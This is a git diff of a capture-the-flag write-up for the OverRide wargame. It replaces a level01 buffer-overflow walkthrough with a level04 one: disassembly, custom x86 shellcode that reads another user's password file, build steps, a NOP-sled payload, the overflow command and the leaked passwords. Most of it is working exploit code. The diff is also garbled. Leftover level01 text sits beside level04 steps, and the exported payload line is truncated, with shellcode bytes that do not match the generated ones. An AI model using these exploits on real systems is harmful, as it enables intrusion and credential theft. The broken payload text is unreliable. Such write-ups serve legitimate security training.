@@ -71,16 +71,112 @@ In addition we see that the user input is not checked. The variable for it is ca
 
 ## objdump
 
-Further useful information can be obtained for the used variables.
-
-The variable a_user_name that we've identified in the decompiled code is a global variable and we can obtain it's address and size:
-
 ```bash
-$ objdump -t ./level01 | grep a_user_name
-0804a040 g     O .bss	00000064              a_user_name
-```
+level04@OverRide:~$ objdump -d level04 
 
-The variable is stored at 0x0804a040 and has the size of 100 bytes (00000064 in hex).
+level04:     file format elf32-i386
+
+[...]
+
+080486c8 <main>:
+ 80486c8:	55                   	push   %ebp
+ 80486c9:	89 e5                	mov    %esp,%ebp
+ 80486cb:	57                   	push   %edi
+ 80486cc:	53                   	push   %ebx
+ 80486cd:	83 e4 f0             	and    $0xfffffff0,%esp
+ 80486d0:	81 ec b0 00 00 00    	sub    $0xb0,%esp
+ 80486d6:	e8 75 fe ff ff       	call   8048550 <fork@plt>
+ 80486db:	89 84 24 ac 00 00 00 	mov    %eax,0xac(%esp)
+ 80486e2:	8d 5c 24 20          	lea    0x20(%esp),%ebx
+ 80486e6:	b8 00 00 00 00       	mov    $0x0,%eax
+ 80486eb:	ba 20 00 00 00       	mov    $0x20,%edx
+ 80486f0:	89 df                	mov    %ebx,%edi
+ 80486f2:	89 d1                	mov    %edx,%ecx
+ 80486f4:	f3 ab                	rep stos %eax,%es:(%edi)
+ 80486f6:	c7 84 24 a8 00 00 00 	movl   $0x0,0xa8(%esp)
+ 80486fd:	00 00 00 00 
+ 8048701:	c7 44 24 1c 00 00 00 	movl   $0x0,0x1c(%esp)
+ 8048708:	00 
+ 8048709:	83 bc 24 ac 00 00 00 	cmpl   $0x0,0xac(%esp)
+ 8048710:	00 
+ 8048711:	75 56                	jne    8048769 <main+0xa1>
+ 8048713:	c7 44 24 04 01 00 00 	movl   $0x1,0x4(%esp)
+ 804871a:	00 
+ 804871b:	c7 04 24 01 00 00 00 	movl   $0x1,(%esp)
+ 8048722:	e8 19 fe ff ff       	call   8048540 <prctl@plt>
+ 8048727:	c7 44 24 0c 00 00 00 	movl   $0x0,0xc(%esp)
+ 804872e:	00 
+ 804872f:	c7 44 24 08 00 00 00 	movl   $0x0,0x8(%esp)
+ 8048736:	00 
+ 8048737:	c7 44 24 04 00 00 00 	movl   $0x0,0x4(%esp)
+ 804873e:	00 
+ 804873f:	c7 04 24 00 00 00 00 	movl   $0x0,(%esp)
+ 8048746:	e8 25 fe ff ff       	call   8048570 <ptrace@plt>
+ 804874b:	c7 04 24 03 89 04 08 	movl   $0x8048903,(%esp)
+ 8048752:	e8 a9 fd ff ff       	call   8048500 <puts@plt>
+ 8048757:	8d 44 24 20          	lea    0x20(%esp),%eax
+ 804875b:	89 04 24             	mov    %eax,(%esp)
+ 804875e:	e8 4d fd ff ff       	call   80484b0 <gets@plt>
+ 8048763:	e9 b2 00 00 00       	jmp    804881a <main+0x152>
+ 8048768:	90                   	nop
+ 8048769:	8d 44 24 1c          	lea    0x1c(%esp),%eax
+ 804876d:	89 04 24             	mov    %eax,(%esp)
+ 8048770:	e8 7b fd ff ff       	call   80484f0 <wait@plt>
+ 8048775:	8b 44 24 1c          	mov    0x1c(%esp),%eax
+ 8048779:	89 84 24 a0 00 00 00 	mov    %eax,0xa0(%esp)
+ 8048780:	8b 84 24 a0 00 00 00 	mov    0xa0(%esp),%eax
+ 8048787:	83 e0 7f             	and    $0x7f,%eax
+ 804878a:	85 c0                	test   %eax,%eax
+ 804878c:	74 1e                	je     80487ac <main+0xe4>
+ 804878e:	8b 44 24 1c          	mov    0x1c(%esp),%eax
+ 8048792:	89 84 24 a4 00 00 00 	mov    %eax,0xa4(%esp)
+ 8048799:	8b 84 24 a4 00 00 00 	mov    0xa4(%esp),%eax
+ 80487a0:	83 e0 7f             	and    $0x7f,%eax
+ 80487a3:	83 c0 01             	add    $0x1,%eax
+ 80487a6:	d0 f8                	sar    %al
+ 80487a8:	84 c0                	test   %al,%al
+ 80487aa:	7e 0e                	jle    80487ba <main+0xf2>
+ 80487ac:	c7 04 24 1d 89 04 08 	movl   $0x804891d,(%esp)
+ 80487b3:	e8 48 fd ff ff       	call   8048500 <puts@plt>
+ 80487b8:	eb 60                	jmp    804881a <main+0x152>
+ 80487ba:	c7 44 24 0c 00 00 00 	movl   $0x0,0xc(%esp)
+ 80487c1:	00 
+ 80487c2:	c7 44 24 08 2c 00 00 	movl   $0x2c,0x8(%esp)
+ 80487c9:	00 
+ 80487ca:	8b 84 24 ac 00 00 00 	mov    0xac(%esp),%eax
+ 80487d1:	89 44 24 04          	mov    %eax,0x4(%esp)
+ 80487d5:	c7 04 24 03 00 00 00 	movl   $0x3,(%esp)
+ 80487dc:	e8 8f fd ff ff       	call   8048570 <ptrace@plt>
+ 80487e1:	89 84 24 a8 00 00 00 	mov    %eax,0xa8(%esp)
+ 80487e8:	83 bc 24 a8 00 00 00 	cmpl   $0xb,0xa8(%esp)
+ 80487ef:	0b 
+ 80487f0:	0f 85 72 ff ff ff    	jne    8048768 <main+0xa0>
+ 80487f6:	c7 04 24 31 89 04 08 	movl   $0x8048931,(%esp)
+ 80487fd:	e8 fe fc ff ff       	call   8048500 <puts@plt>
+ 8048802:	c7 44 24 04 09 00 00 	movl   $0x9,0x4(%esp)
+ 8048809:	00 
+ 804880a:	8b 84 24 ac 00 00 00 	mov    0xac(%esp),%eax
+ 8048811:	89 04 24             	mov    %eax,(%esp)
+ 8048814:	e8 07 fd ff ff       	call   8048520 <kill@plt>
+ 8048819:	90                   	nop
+ 804881a:	b8 00 00 00 00       	mov    $0x0,%eax
+ 804881f:	8d 65 f8             	lea    -0x8(%ebp),%esp
+ 8048822:	5b                   	pop    %ebx
+ 8048823:	5f                   	pop    %edi
+ 8048824:	5d                   	pop    %ebp
+ 8048825:	c3                   	ret    
+ 8048826:	90                   	nop
+ 8048827:	90                   	nop
+ 8048828:	90                   	nop
+ 8048829:	90                   	nop
+ 804882a:	90                   	nop
+ 804882b:	90                   	nop
+ 804882c:	90                   	nop
+ 804882d:	90                   	nop
+ 804882e:	90                   	nop
+ 804882f:	90                   	nop
+
+```
 
 # Vulnerability identification
 
@@ -104,132 +200,128 @@ fgets writes up to 255 bytes from the user input into the variable `a_user_name`
 The username verification only checks for the first 7 characters and does not contain a length check for the user input. 
 That makes this user input a suitable place to put the shellcode `\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x89\xc1\x89\xc2\xb0\x0b\xcd\x80` which with 23 bytes is short enough to fit into the limit of 100 bytes, even when concatenating the expected username `dat_wil` in front of it to pass the username verification.
 
-## Shellcode address calculation
+## Shellcode creation
 
-From the disassembled code 
+
+```asm
+.section .text
+.global shellcode
+.type shellcode, @function
+
+shellcode:
+    jmp 1f
+
+shell:
+    # -------------------------------------------------------------
+    # 1. open(filename, flags) -> sys_open (syscall 5)
+    # -------------------------------------------------------------
+    pop %ebx                # Pop address of null-terminated filename into EBX
+    xor %eax, %eax
+    mov $5, %al             # sys_open
+    xor %ecx, %ecx          # O_RDONLY (0)
+    int $0x80
+
+    # Test for open error (negative EAX)
+    test %eax, %eax
+    js exit_error
+    mov %eax, %esi          # Save returned FD in ESI
+
+    # -------------------------------------------------------------
+    # 2. read(fd, buf, count) -> sys_read (syscall 3)
+    # -------------------------------------------------------------
+    xor %eax, %eax
+    mov $0x80, %al      # EAX = 128 (Opcode: b0 80)
+    sub %eax, %esp      # ESP = ESP - 128 (Opcode: 29 c4)
+    xor %eax, %eax
+    mov $3, %al             # sys_read
+    mov %esi, %ebx          # File descriptor
+    mov %esp, %ecx          # Point ECX to stack buffer
+    xor %edx, %edx
+    mov $128, %dl           # Read up to 128 bytes
+    int $0x80
+
+    # Check read return value
+    test %eax, %eax
+    js exit_error
+    mov %eax, %edx          # EAX contains number of bytes actually read -> EDX for write
+
+    # -------------------------------------------------------------
+    # 3. write(stdout, buf, count) -> sys_write (syscall 4)
+    # -------------------------------------------------------------
+    xor %eax, %eax
+    mov $4, %al             # sys_write
+    xor %ebx, %ebx
+    inc %ebx                # STDOUT_FILENO (1)
+                            # ECX still points to buffer
+                            # EDX holds byte count from sys_read
+    int $0x80
+
+    # -------------------------------------------------------------
+    # 4. close(fd) -> sys_close (syscall 6)
+    # -------------------------------------------------------------
+    xor %eax, %eax
+    mov $6, %al             # sys_close
+    mov %esi, %ebx          # File descriptor
+    int $0x80
+
+    # -------------------------------------------------------------
+    # 5. exit(0) -> sys_exit (syscall 1)
+    # -------------------------------------------------------------
+    xor %eax, %eax
+    mov $1, %al             # sys_exit
+    xor %ebx, %ebx          # Exit code 0
+    int $0x80
+
+exit_error:
+    xor %eax, %eax
+    mov $1, %al             # sys_exit
+    xor %ebx, %ebx
+    inc %ebx                # Exit code 1
+    int $0x80
+
+1:
+    call shell
+    .asciz "/home/users/level05/.pass"       # Filename string to open and read
+
+.size shellcode, .-shellcode
+```
 
 ```bash
-8048521:    c7 04 24 40 a0 04 08     movl   $0x804a040,(%esp)
-8048528:    e8 43 fe ff ff           call   8048370 <fgets@plt>
+gcc -m32 -fno-pie -fPIC -fno-stack-protector -c /tmp/shellcode.S -o /tmp/shellcode.o
 ```
-we know that the address of the first user input is written into `0x804a040` aka `a_user_name`. As the required string to pass the validation has the length of 7 bytes, we can simply try add arbitrary characters afterwards and check the content of the respective memory in gdb.
-
-```gdb
-level01@OverRide:~$ gdb -q ./level01 
-Reading symbols from /home/users/level01/level01...(no debugging symbols found)...done.
-(gdb) break verify_user_pass
-Breakpoint 1 at 0x80484a8
-(gdb) run
-Starting program: /home/users/level01/level01 
-********* ADMIN LOGIN PROMPT *********
-Enter Username: dat_wilabcdefghijklmnopqrstuvwxyz
-verifying username....
-
-Enter Password: 
-1234
-
-Breakpoint 1, 0x080484a8 in verify_user_pass ()
-(gdb) x/32bx 0x804a040
-0x804a040 <a_user_name>:	0x64	0x61	0x74	0x5f	0x77	0x69	0x6c	0x61
-0x804a048 <a_user_name+8>:	0x62	0x63	0x64	0x65	0x66	0x67	0x68	0x69
-0x804a050 <a_user_name+16>:	0x6a	0x6b	0x6c	0x6d	0x6e	0x6f	0x70	0x71
-0x804a058 <a_user_name+24>:	0x72	0x73	0x74	0x75	0x76	0x77	0x78	0x79
+```bash
+objcopy -O binary -j .text /tmp/shellcode.o /tmp/shellcode.bin
 ```
-
-Our assumption that the input is stored contiguously is confirmed by inspecting the memory in GDB and we obtain `0x804a047` by simply adding the used 7 bytes to the start of the variable address.
-
-`0x0804a040 + 7 = 0x0804a047`
-
-## Return-address overwrite
-
-The second user input is stored in a variable, that only can hold 64 bytes, but the fgets takes up to 100 bytes from the user input. This gives us the possibility to overflow the memory.
-In gdb we can check, how we can overwrite the stored address pointers for the respective run:
-
-```gdb
-level01@OverRide:~$ gdb -q ./level01 
-Reading symbols from /home/users/level01/level01...(no debugging symbols found)...done.
-(gdb) run
-Starting program: /home/users/level01/level01 
-********* ADMIN LOGIN PROMPT *********
-Enter Username: dat_wil
-verifying username....
-
-Enter Password: 
-aaaabbbbccccddddeeeeffffgggghhhhiiiijjjjkkkkllllmmmmnnnnooooppppqqqqrrrrssssttttuuuuvvvvwwwwxxxxyyyyzzzz
-nope, incorrect password...
-
-
-Program received signal SIGSEGV, Segmentation fault.
-0x75757575 in ?? ()
-(gdb) i r
-eax            0x1	1
-ecx            0xffffffff	-1
-edx            0xf7fd08b8	-134412104
-ebx            0x72727272	1920103026
-esp            0xffffd710	0xffffd710
-ebp            0x74747474	0x74747474
-esi            0x0	0
-edi            0x73737373	1936946035
-eip            0x75757575	0x75757575
-eflags         0x10286	[ PF SF IF RF ]
-cs             0x23	35
-ss             0x2b	43
-ds             0x2b	43
-es             0x2b	43
-fs             0x0	0
-gs             0x63	99
+```bash
+xxd -p -c 0 /tmp/shellcode.bin | sed 's/../\\x&/g' | tr -d '\n'
 ```
-
-The register state shows that data from our input has overwritten several saved stack values. Most importantly, EIP contains 0x75757575, demonstrating control over the saved return address.
-
-| Register | Value | Interpretation |
-| -------- | ----- | -------------- |
-| EBX | 0x72727272 | Overwritten with rrrr |
-| EDI | 0x73737373 | Overwritten with ssss |
-| EBP | 0x74747474 | Overwritten with tttt |
-| EIP | 0x75757575 | Instruction pointer overwritten with uuuu |
-
-The instruction pointer (EIP) identifies the address of the next instruction to execute on 32-bit x86. By overwriting the saved return address, the overflow can redirect control flow when the vulnerable function returns.  
-
-The next step is to establish the exact offset to the saved return address and verify the location and accessibility of the intended destination. 
-```
-aaaa  0–3
-bbbb  4–7
-cccc  8–11
-...
-ssss  72–75
-tttt  76–79
-uuuu  80–83
-```
-The first byte of EIP is reached after 80 bytes of input. The four bytes at offsets 80–83 overwrite EIP with 0x75757575 (uuuu). This is our necessary offset.
-
-
-# Payload explanation
 
 ```bash
-(python -c 'import struct, sys, time; \
-target = struct.pack("<I", 0x0804a047); \
-input1 = "dat_wil" + "\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x89\xc1\x89\xc2\xb0\x0b\xcd\x80"; \
-input2 = "B"*80 + target; \
-sys.stdout.write(input1 + "\n"); \
-sys.stdout.flush(); \
-time.sleep(0.5); \
-sys.stdout.write(input2 + "\n"); \
-sys.stdout.flush()'; cat) | ./level01
+\xeb\x4b\x5b\x31\xc0\xb0\x05\x31\xc9\xcd\x80\x85\xc0\x78\x35\x89\xc6\x31\xc0\xb0\x80\x29\xc4\x31\xc0\xb0\x03\x89\xf3\x89\xe1\x31\xd2\xb2\x80\xcd\x80\x85\xc0\x78\x1b\x89\xc2\x31\xc0\xb0\x04\x31\xdb\x43\xcd\x80\x31\xc0\xb0\x06\x89\xf3\xcd\x80\x31\xc0\xb0\x01\x31\xdb\xcd\x80\x31\xc0\xb0\x01\x31\xdb\x43\xcd\x80\xe8\xb0\xff\xff\xff\x2f\x68\x6f\x6d\x65\x2f\x75\x73\x65\x72\x73\x2f\x6c\x65\x76\x65\x6c\x30\x35\x2f\x2e\x70\x61\x73\x73\x00
 ```
 
-* input1 contains the string to bypass the username verification and a shellcode to spawn a shell
-* input1 is sent first because the program requests the username before the password
-* input2 contains the offset to override the instruction pointer eip and the address to our injected shellcode
-* The delay and flush() calls help ensure that the first input is delivered before the second input is written.
-* The trailing cat keeps the pipe's input open, which can be useful if the spawned shell needs to receive further commands interactively.
+## Shellcode injection
 
 ```bash
-cat /home/users/level02/.pass
+export PAYLOAD=$(python -c 'print "\x90"*100000 + "\xeb\x4b\x5b\x31\xc0\xb0\x05\x31\xc9\xcd\x80\x85\xc0\x78\x35\x89\xc6\x31\xc0\xb0\x80\x29\xc4\x31\xc0\xb0\x03\x89\xf3\x89\xe1\x80\x85\xc0\x78\x1b\x89\xc2\x31\xc0\xb0\x04\x31\xdb\x43\xcd\x80\x31\xc0\xb0\x06\x89\xf3\xcd\x80\x31\xc0\xb0\x01\x31\xdb\xcd\x80\x31\xc0\xb0\x01\x31\xdb\x43\xcd\x80\xe8\xb0\xff\x6d\x65\x2f\x75\x73\x65\x72\x73\x2f\x6c\x65\x76\x65\x6c\x30\x35\x2f\x2e\x70\x61\x73\x73\x00
 ```
 
-and is
+## Calling Shellcode
+
+In terminal:
+```bash
+(python -c 'print("\0"*156 + "\xae\x58\xfe\xff")'; cat) | ./level04
+```
+
+Output:
 
 ```
-PwBLgNa8p8MTKW57S7zxVAQCxnCpV8JqTTs9XEBv
+Give me some shellcode, k
+3v8QLcN5SAhPaZZfEasfmXdwyR59ktDEMAwHF3aN
+child is exiting...
+```
+
+This gives us the password for the next level.
+```
+3v8QLcN5SAhPaZZfEasfmXdwyR59ktDEMAwHF3aN
 ```
